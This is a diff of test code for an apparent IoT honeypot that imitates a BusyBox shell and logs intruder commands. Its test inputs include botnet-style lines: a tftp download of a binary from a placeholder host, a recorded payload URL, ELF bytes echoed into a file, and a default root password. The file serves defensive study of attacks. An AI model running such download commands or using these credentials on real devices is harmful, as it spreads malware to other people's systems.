@@ -20,7 +20,8 @@ def test_session_answers_like_busybox():
     s = Session(ShellConfig())
     assert s.run_line("/bin/busybox ECCHI") == b"ECCHI: applet not found\r\n"
     assert s.run_line("enable") == b"-sh: enable: not found\r\n"
-    assert s.run_line("system; shell; sh") == b""
+    assert s.run_line("system; shell; sh").startswith(
+        b"-sh: system: not found\r\n-sh: shell: not found\r\n\r\n\r\nBusyBox")
     assert s.run_line("/bin/busybox echo -e '\\147\\141\\171'") == b"gay\r\n"
     assert s.run_line("cat /bin/echo") == ELF_HEADER
     assert b"ARMv7" in s.run_line("cat /proc/cpuinfo")
@@ -34,7 +35,7 @@ def test_session_answers_like_busybox():
     assert s.downloads == ["http://198.51.100.9/bins/x.arm7"]
     s.run_line("tftp -g -r mips 203.0.113.4; echo -ne '\\x7f\\x45\\x4c\\x46' > .s")
     assert "203.0.113.4" in s.downloads and s.echo_bytes == 4
-    assert s.run_line("foo") == b"-sh: foo: not found\r\n"
+    assert s.run_line("foo") == b"sh: foo: not found\r\n"
     assert len(s.commands) == 11
 
 
@@ -230,3 +231,22 @@ def test_truncated_says_whether_something_is_missing():
     assert d["commands"][0] == line and d["truncated"] is False
     assert session("echo " + "b" * 5000)["truncated"] is True  # longer than a terminal's line
     assert session("echo " + "b" * 2000, max_input_bytes=1024)["truncated"] is True
+
+
+def test_router_words_and_the_inner_shell():
+    s = Session(ShellConfig())
+    for word in ("enable", "system", "shell", "linuxshell", "start"):
+        assert s.run_line(word) == f"-sh: {word}: not found\r\n".encode()
+    assert b"built-in shell (ash)" in s.run_line("sh")
+    assert s.run_line("nonsense") == b"sh: nonsense: not found\r\n"
+    assert s.run_line("sh ./x.sh") == b""
+    assert s.run_line("/bin/busybox ECCHI") == b"ECCHI: applet not found\r\n"
+
+
+def test_every_command_gets_a_prompt_even_sent_all_at_once():
+    recs = run_shell(ShellConfig(), [("login: ", "root\r\n"), ("Password: ", "xc3511\r\n"),
+                                     ("# ", "enable\r\nsystem\r\nshell\r\nsh\r\n"
+                                            "/bin/busybox ECCHI\r\n"),
+                                     ("ECCHI: applet not found", "exit\r\n")])
+    d = recs[0]["detail"]
+    assert len(d["commands"]) == d["answered"] == 5
